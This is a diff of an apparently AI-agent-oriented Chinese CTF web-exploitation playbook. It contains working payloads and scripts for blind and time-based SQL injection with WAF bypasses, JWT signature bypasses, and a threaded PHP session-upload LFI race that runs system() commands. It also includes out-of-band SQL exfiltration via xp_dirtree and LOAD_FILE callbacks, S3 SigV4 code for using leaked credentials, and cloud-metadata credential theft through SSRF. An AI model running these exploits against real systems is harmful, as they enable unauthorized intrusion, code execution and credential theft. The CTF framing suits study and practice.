@@ -14,7 +14,7 @@
 ## SQLi 盲注二分提取（SQLi blind binary search）
 判 oracle 类型（报错/布尔/延时）后，`python_exec` 用 httpx AsyncClient 按 ASCII 32-126 折半逐字符提取（每字符约 7 请求），脚本 `save_name` 存入 custom_scripts_dir 跨题复用；禁止逐轮手猜。Allowlist/WAF 绕过按序轮换：URL 编码 → 双重 URL 编码 → `/**/` 注释插值 → 大小写混写 → 等价函数（`MID/SUBSTR/LEFT`）→ HPP 参数污染（`?id=1&id=1'`）→ chunked 分块。
 
-## JWT 鉴权测试顺序（JWT auth testing）
+## JWT 鉴权绕过测试顺序（JWT auth bypass testing jku jwks alg）
 `python_exec` + pyjwt 免验解码 Header/Payload；依次验证：`alg=none` 空签名、RS256→HS256 公钥混淆、`kid` 路径穿越（`../../dev/null` 空密钥）、`jku`/`x5u` 注入（配 `callback_listener` 验证回连）、弱密钥词表爆破。命中后换角色 claim 重放全部路由。
 
 ## 模板注入与反序列化（SSTI deserialization）
@@ -61,25 +61,43 @@ LFI 有包含点但无文件上传落盘路径时的补链顺序：① `php://fi
 ## 时间盲注方言与自动化骨架（blind sqli time based sleep benchmark pg_sleep binary search）
 延时 oracle 判定：`batch_probe fuzz_payloads` 并发投方言载荷观察耗时聚类——MySQL `SLEEP(5)`/`BENCHMARK(5000000,MD5(1))`、PostgreSQL `pg_sleep(5)`、MSSQL `WAITFOR DELAY '0:0:5'`、Oracle `dbms_pipe.receive_message(('a'),5)`、SQLite `randomblob(200000000)`；WAF 拦关键字用等价写法 `SLEEP(5)/*'/*x*/'*/`、`sleep(5)` 大小写、`sleep\0(5)`。自动化骨架（`python_exec`、`save_name` 复用）：httpx AsyncClient 单会话顺序测（延时函数禁并发，防干扰计时），每字符 ASCII 二分 7 请求，基线耗时先测 3 次取均值，`t>基线+4s` 判真；网络抖动大时改条件布尔盲注（回显差异）优先。无回显无延时的完全盲注走 `callback_listener` DNS/HTTP 外带（Windows `xp_dirtree '\\<回调>\a'`、MySQL `LOAD_FILE(CONCAT('\\\\',(SELECT pwd),'.<回调>\\x'))` 需 SMB，Linux 环境用 `INTO OUTFILE` 写到可 HTTP 读路径）。成功判定：耗时差异稳定可提取数据；3 轮计时无规律排除改布尔。
 
-## LFI session upload_progress 条件竞争标准流程（PHP_SESSION_UPLOAD_PROGRESS race LFI tmp sess）
-前置确认：LFI 包含点 + `session.upload_progress.enabled=On`（`phpinfo` 或默认假设）且能读到 `/tmp/sess_<PHPSESSID>`。**明令禁止仅手工单次 `curl` 试探**——session 文件在请求结束即被清空，单次几乎必败，必须脚本化并发。标准流程：① `python_exec`（`save_name` 复用）起线程 A：`httpx` 循环 POST 目标任意 multipart 端点，表单带 `PHP_SESSION_UPLOAD_PROGRESS=<?php system('cat /flag* /flag 2>/dev/null'); echo 'X_MARKER';?>` 与 `PHP_SESSION_UPLOAD_PROGRESS` 同名表单字段前缀写入（Cookie 带 `PHPSESSID=attacker123`）；② 线程 B：并发 GET LFI 点 `?file=/tmp/sess_attacker123` 循环 ≥200 次读 session 文件；③ 判定信号：任一次响应含 `X_MARKER` 或命令输出即竞态命中，立即记 `fact` 并固化脚本参数再重放收 Flag。会话复用 `http_client` 同名罐 Cookie 或显式 `cookies={"PHPSESSID":"..."}`；单端点无上传点时对任意 POST 接口投递该字段同样写 session。
-
-## LFI 会话竞争最小并发脚本骨架（session upload progress race script skeleton）
-单端点、单会话同步竞争读写，`python_exec` 运行（`save_name` 复用，`timeout` 内收敛，严禁手工单次 curl 瞎试）：
+## LFI session upload_progress 有界条件竞争（PHP_SESSION_UPLOAD_PROGRESS race LFI tmp sess script skeleton）
+- **触发信号/前置条件**：已确认 LFI 包含点、`session.upload_progress.enabled=On`（须由 `phpinfo` 或源码证实，禁止默认假设）且 `/tmp/sess_<PHPSESSID>` 可读；LFI 参数名（`page/file/path`）与 session 路径先用 `php://filter` 读源码确认。session 文件在请求结束即清空，手工单次 `curl` 几乎必败。
+- **真实依赖**：`python_exec`、已装 `httpx` 与 Python 标准库 `threading/time`；`save_name` 固化脚本，会话可复用 `http_client` 同名罐 Cookie。
+- **参数化 payload**：`<TARGET>`、`<LFI_PATH>`、`<UPLOAD_PATH>`、`<SID>`、`<COMMAND>` 均按目标替换；写入字段 `PHP_SESSION_UPLOAD_PROGRESS=<?php system('<COMMAND>'); echo 'X_MARKER';?>`，Cookie 为 `PHPSESSID=<SID>`。单端点无上传点时，可对任意 multipart POST 接口投递该字段。
+- **可执行步骤**：写线程向 `<UPLOAD_PATH>` 循环 POST multipart，读线程并发请求 `<LFI_PATH>?page=/tmp/sess_<SID>`；共享 `Event` 命中即停，并同时设置 25 秒 deadline 与每线程最多 200 次上限：
 ```python
-import threading, httpx; BASE="http://TARGET"; SID="tihu123"; hit=threading.Event()
+import threading, time, httpx
+BASE, UPLOAD, LFI, SID = "<TARGET>", "<UPLOAD_PATH>", "<LFI_PATH>", "<SID>"
+COMMAND = "<COMMAND>"
+hit = threading.Event(); deadline = time.monotonic() + 25
+payload = "<?php system('" + COMMAND + "'); echo 'X_MARKER';?>"
 def writer():
-    while not hit.is_set():
-        httpx.post(BASE+"/", files={"f":("x.txt",b"a")},
-            data={"PHP_SESSION_UPLOAD_PROGRESS":"<?php system('cat /flag* /flag');echo 'X_MARKER';?>"},
-            cookies={"PHPSESSID":SID}, timeout=5)
+    for _ in range(200):
+        if hit.is_set() or time.monotonic() >= deadline: break
+        try:
+            httpx.post(BASE + UPLOAD, files={"f": ("x.txt", b"a")},
+                data={"PHP_SESSION_UPLOAD_PROGRESS": payload},
+                cookies={"PHPSESSID": SID}, timeout=3)
+        except httpx.HTTPError: pass
 def reader():
-    while not hit.is_set():
-        r=httpx.get(f"{BASE}/?page=/tmp/sess_{SID}", cookies={"PHPSESSID":SID}, timeout=5)
-        if "X_MARKER" in r.text: print(r.text); hit.set()
-ts=[threading.Thread(target=writer) for _ in range(4)]+[threading.Thread(target=reader) for _ in range(6)]; [t.start() for t in ts]; [t.join() for t in ts]
+    for _ in range(200):
+        if hit.is_set() or time.monotonic() >= deadline: break
+        try:
+            r = httpx.get(BASE + LFI + "?page=/tmp/sess_" + SID,
+                cookies={"PHPSESSID": SID}, timeout=3)
+            if "X_MARKER" in r.text:
+                print(r.text); hit.set(); break
+        except httpx.HTTPError: pass
+threads = [threading.Thread(target=writer) for _ in range(4)] + [threading.Thread(target=reader) for _ in range(6)]
+for t in threads: t.start()
+for t in threads: t.join()
+print("RACE_HIT=" + str(hit.is_set()))
 ```
-判定信号：任一响应含 `X_MARKER` 或命令输出（`uid=`/Flag 正文）即命中 → 立即 `hit.set()` 收敛并固化参数重放收 Flag；写线程 4~8 条 + 读线程 4~10 条起步，30s 无果加写线程密度或换 multipart 端点；LFI 点参数名（`page/file/path`）与 session 文件名 `/tmp/sess_<SID>` 先用 `php://filter` 读源码确认。脚本结构：写/读双线程共享 `Event` 停止，读线程命中即全局退出，防挂死。
+- **成功 oracle**：`RACE_HIT=True` 且真实目标响应同时含 `X_MARKER` 与 `<COMMAND>` 的新输出；固化最小参数并独立重放一次后再提交。只有字段回显、旧缓存响应或 `RACE_HIT=False` 不算成功。
+- **失败判定/假阳性排除**：先以 `<COMMAND>` 为 `printf X_CONTROL` 验证命令上下文，再以无 LFI 或错误 SID 作负对照；`X_MARKER` 只证明预期代码路径，必须与独立命令输出共同判定，排除页面自回显。
+- **止损边界**：总 deadline 25 秒、每线程 200 次、单请求 3 秒、`python_exec timeout_sec<=30`；到时或异常率持续升高立即停，禁止通过加线程、长 sleep 或取消上限续试。
+- **回退路径**：无 `session.upload_progress` 时转 `/proc/self/fd/N`、日志投毒、`pearcmd.php`；有 LFI 但无法竞态时转 `php://filter` 读源码/配置、其他上传落点或鉴权逻辑，并记录 `tried/observed/excluded`。
 
 ## 单包末字节竞态同步骨架（single packet last byte race TOCTOU raw socket race_burst barrier）
 触发指纹：兑换码/优惠券/限购/余额转账类 TOCTOU 接口，`batch_probe race_burst` 齐射后状态分布无差异组（N 路全部同状态码同长度）或仅偶发 1~2 次命中——race_burst 的同步是应用层 `Event` 屏障整请求齐发，每连接建连/TLS 握手抖动带来毫秒级离散，且 burst ≤30、无法预热连接后留尾字节，极窄竞态窗口打不齐。此时改 `python_exec` 裸 socket 末字节同步：全部连接先发「除末 26 字节外的完整请求」（服务端因 Content-Length 不足只缓存不解析），再一个紧密循环补发末 26 字节，把 N 路触发时刻压到近似同拍。依赖：`python_exec` 标准库 socket（HTTPS 场景 `ssl.wrap_socket` 包一层后同法）；`<TARGET>`/`<PATH>`/`<CODE>`/`<USER>` 全参数化占位。骨架（`save_name` 复用，`timeout` 内收敛）：
@@ -110,14 +128,21 @@ for i, s in enumerate(socks):
 ```python
 # SigV4 手签验活/列桶；<TARGET>=S3 host、<BUCKET>、<AWS_REGION>、<ACCESS_KEY>/<SECRET_KEY>/<SESSION_TOKEN> 均为占位符，从泄露凭据代入
 import hashlib, hmac, httpx, datetime
-def s3_req(method, path, host, region, ak, sk, token="", payload=b""):
+from urllib.parse import quote
+def s3_req(method, path, host, region, ak, sk, token="", payload=b"", query=""):
     now = datetime.datetime.now(datetime.timezone.utc)  # 时钟偏差校验要求真实当前时间，勿写死
     amz_date, date = now.strftime("%Y%m%dT%H%M%SZ"), now.strftime("%Y%m%d")
     ph = hashlib.sha256(payload).hexdigest()
     hdrs = [("host", host), ("x-amz-content-sha256", ph), ("x-amz-date", amz_date)]
     if token: hdrs.append(("x-amz-security-token", token))
     sh = ";".join(k for k, _ in hdrs)
-    canon = method + "\n" + path + "\n\n" + "".join(f"{k}:{v}\n" for k, v in hdrs) + "\n" + sh + "\n" + ph
+    canonical_uri = quote(path or "/", safe="/-_.~")
+    pairs = []
+    for item in query.split("&") if query else []:
+        key, _, value = item.partition("=")
+        pairs.append((quote(key, safe="-_.~"), quote(value, safe="-_.~")))
+    canonical_query = "&".join(f"{k}={v}" for k, v in sorted(pairs))
+    canon = method + "\n" + canonical_uri + "\n" + canonical_query + "\n" + "".join(f"{k}:{v}\n" for k, v in hdrs) + "\n" + sh + "\n" + ph
     scope = f"{date}/{region}/s3/aws4_request"
     ts = f"AWS4-HMAC-SHA256\n{amz_date}\n{scope}\n" + hashlib.sha256(canon.encode()).hexdigest()
     k = hmac.new(b"AWS4" + sk.encode(), date.encode(), hashlib.sha256).digest()
@@ -125,12 +150,14 @@ def s3_req(method, path, host, region, ak, sk, token="", payload=b""):
     sig = hmac.new(k, ts.encode(), hashlib.sha256).hexdigest()
     h = {k: v for k, v in hdrs if k != "host"}
     h["Authorization"] = f"AWS4-HMAC-SHA256 Credential={ak}/{scope}, SignedHeaders={sh}, Signature={sig}"
-    return httpx.request(method, f"https://{host}{path}", headers=h, timeout=10)
+    url = f"https://{host}{canonical_uri}" + (f"?{canonical_query}" if canonical_query else "")
+    return httpx.request(method, url, headers=h, content=payload, timeout=10)
 r = s3_req("GET", "/<BUCKET>/", "<TARGET>", "<AWS_REGION>", "<ACCESS_KEY>", "<SECRET_KEY>", "<SESSION_TOKEN>")  # 无临时 token 时 SESSION_TOKEN 传空串 ""，不要传占位字符串
+# list-type 变体：s3_req(..., query="list-type=2")；query 传未编码键值，函数统一编码、排序并参与签名
 print(r.status_code, r.text[:500])
 ```
 
-成功判定 oracle：200 且 body 为 `ListBucketResult`/JSON 桶列表 → 凭据有效（身份即确认），继续逐桶 GET 对象找备份/导出/上传目录读 Flag/配置；`InvalidAccessKeyId` → 凭据无效换源；`AccessDenied`/`SignatureDoesNotMatch` → 改试 `/?list-type=2`、换 `<BUCKET>` 变体再判（注意：list-type 变体需给 `s3_req` 增加 query 参数，且该参数须参与 canonical query 计算——当前骨架 canon 的 path 后 query 段为空串，直接拼 URL 会 SignatureDoesNotMatch）。失败停损：同一凭据 3 种路径（根列桶/指定桶/list-type 变体）均 SignatureDoesNotMatch → 记 `rule_out` 该凭据转下一条泄露源。`ssrf` 场景从 `169.254.169.254` IAM 角色接口拿临时凭据后同链打（见 SSRF 节）。④ 串联内部 API：凭据/桶名常是内部服务的配置 — 从泄露的配置文件 `code_inspect search` 提内部域名/端口/路由（`/internal/`、`/api/admin/`），逐条 `http_client` 验证并挂 `target` 节点；桶里拿到的 `.env` 再喂回 ① 形成新凭据链。⑤ 凭据→内网接口→越权重放链（权限联动验证路线）：对每条泄露凭据按序换装三头格式重放内网路由——`Authorization: Bearer <token>`、`X-Api-Key: <key>`、`X-Internal-Auth: <secret>`（先 `batch_probe fuzz_payloads` 对一条探测路由并发试三种头位）；低权会话 + 高权凭据头组合测垂直越权（普通用户 Cookie + admin token 头并投），改 `id/userId/tenant` 参数横向枚举他人对象；桶内 DB dump/JWT_SECRET 直接 `python_exec` 伪造 admin 签名 session 回打 Web 路由。每步实证后才记 `verified`。
+成功判定 oracle：200 且 body 为 `ListBucketResult`/JSON 桶列表 → 凭据有效（身份即确认），继续逐桶 GET 对象找备份/导出/上传目录读 Flag/配置；`InvalidAccessKeyId` → 凭据无效换源；`AccessDenied`/`SignatureDoesNotMatch` → 改试 `query="list-type=2"`、换 `<BUCKET>` 变体再判。所有 query 键值必须经上面统一编码、排序并进入 canonical query，禁止签名后另拼 URL。失败停损：同一凭据 3 种路径（根列桶/指定桶/list-type 变体）均 SignatureDoesNotMatch → 记 `rule_out` 该凭据转下一条泄露源。`ssrf` 场景从 `169.254.169.254` IAM 角色接口拿临时凭据后同链打（见 SSRF 节）。④ 串联内部 API：凭据/桶名常是内部服务的配置 — 从泄露的配置文件 `code_inspect search` 提内部域名/端口/路由（`/internal/`、`/api/admin/`），逐条 `http_client` 验证并挂 `target` 节点；桶里拿到的 `.env` 再喂回 ① 形成新凭据链。⑤ 凭据→内网接口→越权重放链（权限联动验证路线）：对每条泄露凭据按序换装三头格式重放内网路由——`Authorization: Bearer <token>`、`X-Api-Key: <key>`、`X-Internal-Auth: <secret>`（先 `batch_probe fuzz_payloads` 对一条探测路由并发试三种头位）；低权会话 + 高权凭据头组合测垂直越权（普通用户 Cookie + admin token 头并投），改 `id/userId/tenant` 参数横向枚举他人对象；桶内 DB dump/JWT_SECRET 直接 `python_exec` 伪造 admin 签名 session 回打 Web 路由。每步实证后才记 `verified`。
 
 ## 自定义 Header 签名校验架构级推理（custom header signature hmac reasoning priority）
 **架构级推理优先于暴力枚举：明令禁止无依据暴力枚举数万密钥或 HMAC 候选**。推理优先级清单：① 先扒前端 JS：`curl` 拉全部 JS 后 `code_inspect search` 搜 `signature|sign|hmac|md5|sha256|timestamp|nonce`，定位签名生成函数并 `python_exec` 复现（密钥硬编码、纯时间戳+md5、token+nonce 拼接是三大常态）；② 常见组合按序试：`md5(token+ts)`、`md5(md5(body)+ts)`、`sha256(path+ts+secret)`、`hmac-sha256(key=secret, msg=ts+path)`——用泄露源码或 debug 响应差分反推拼接顺序；③ 查泄露源码/配置（备份文件族、git 泄露、heapdump、env）找 `SECRET`/`SIGN_KEY`；④ 服务端报错差分：故意改时间戳/删字段观察报错文案顺序推断校验项。命中后脚本化生成签名 `save_name` 复用打全部受保护路由。JS 无签名逻辑且无源码时改攻其上游（获取合法 token 的入口）而非爆破。增密线索：JS 混淆时搜 `CryptoJS|jsencrypt|generateSign|axios.interceptors|window.requestSign` 定拦截器；时间窗校验差分——重放 5 分钟前旧签名回「签名过期」即证明 `ts` 参与摘要；sourcemap/webpack chunk 未删时 `code_inspect read_lines` 直接还原生成函数。
